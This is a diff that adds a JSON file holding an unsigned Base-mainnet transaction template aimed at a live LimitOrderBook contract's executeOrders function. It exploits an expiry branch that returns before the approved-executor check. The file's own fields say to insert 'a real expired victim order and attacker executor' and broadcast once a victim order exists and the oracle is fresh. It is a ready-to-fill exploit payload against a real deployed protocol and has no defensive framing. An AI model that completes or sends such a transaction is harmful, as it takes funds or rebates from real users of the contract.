@@ -1,0 +1,19 @@
+{
+  "chain_id": 8453,
+  "network": "Base mainnet",
+  "status": "NO-GO_TEMPLATE_ONLY",
+  "note": "Unsigned template for EX-30 LimitOrderBook.executeOrders with a zero digest placeholder. No keys/signatures. Live state has 0 active orders across all 60 order books and all markets closed/stale-oracle; NOT broadcastable. Replace <ORDER_DIGEST> and <EXECUTOR_ADDRESS> (and <SENDER_ADDRESS>/<NONCE>) with a real expired victim order and attacker executor once a victim order exists and oracle is fresh.",
+  "transactions": [
+    {
+      "step": "execute_expired_order_rebate",
+      "to": "0xCc4373760c536d15F2cd4d8873298Da20EDEb2fC",
+      "from": "<SENDER_ADDRESS>",
+      "value": "0",
+      "nonce": "<NONCE>",
+      "gas": "400000",
+      "data": "0xe905f3d10000000000000000000000000000000000000000000000000000000000000080000000000000000000000000000000000000000000000000000000000000c0de00000000000000000000000000000000000000000000000000000000000000c000000000000000000000000000000000000000000000000000000000000000e00000000000000000000000000000000000000000000000000000000000000001000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+      "decoded": "LimitOrderBook(perp 100000).executeOrders([bytes32(0) template], executor=0x...c0DE, [], [])",
+      "warning": "Template digest is zero; replace with real digest from pollRange/getOrders. Caller must be unapproved or any caller; expiry branch returns before approvedExecutor check."
+    }
+  ]
+}
